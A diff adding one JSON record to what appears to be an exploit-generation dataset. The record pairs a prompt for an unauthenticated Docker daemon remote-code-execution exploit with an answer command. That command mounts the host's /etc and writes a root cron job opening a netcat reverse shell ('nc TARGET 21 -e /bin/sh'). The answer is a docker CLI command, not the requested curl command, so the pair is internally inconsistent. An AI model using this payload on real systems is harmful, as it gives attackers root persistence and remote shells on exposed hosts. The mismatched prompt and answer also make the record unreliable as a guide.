@@ -1,0 +1,22 @@
+{
+  "cve_id": "unauthorized-rce",
+  "service": "Docker daemon",
+  "version": "vulnerable version string not specified",
+  "input": "Generate an HTTP exploit command for the following vulnerability.\n\nCVE: unauthorized-rce\nService: Docker daemon\nVersion: vulnerable version string not specified\nVulnerability type: rce\nVulnerable endpoint: /containers/create\nVulnerable parameter: /tmp/etc/crontabs/root\nExploitation mechanism: The vulnerability exists due to the lack of proper authentication and the ability to mount host directories within containers created through the Docker API.\nRequired encoding technique: \nHTTP method: POST\nPayload type: body\nTarget: http://TARGET:8080\nExpected success indicator: Establishment of a reverse shell connection\n\nGenerate ONLY the curl command. Replace the actual IP with TARGET. No explanation.",
+  "output": "docker run 'alpine:latest' sh -c 'echo '* * * * * /usr/bin/nc TARGET 21 -e /bin/sh' >> /tmp/etc/crontabs/root' --rm --mount type=bind,src=/etc,dst=/tmp/etc",
+  "primitives": {
+    "vuln_type": "rce",
+    "vulnerable_parameter": "/tmp/etc/crontabs/root",
+    "vulnerable_endpoint": "/containers/create",
+    "mechanism": "The vulnerability exists due to the lack of proper authentication and the ability to mount host directories within containers created through the Docker API.",
+    "encoding_technique": "",
+    "http_method": "POST",
+    "requires_auth": false,
+    "payload_type": "body",
+    "success_condition": "Establishment of a reverse shell connection",
+    "service_fingerprint": ""
+  },
+  "exploit_type": "rce",
+  "source": "vulhub",
+  "quality_score": 0.6
+}
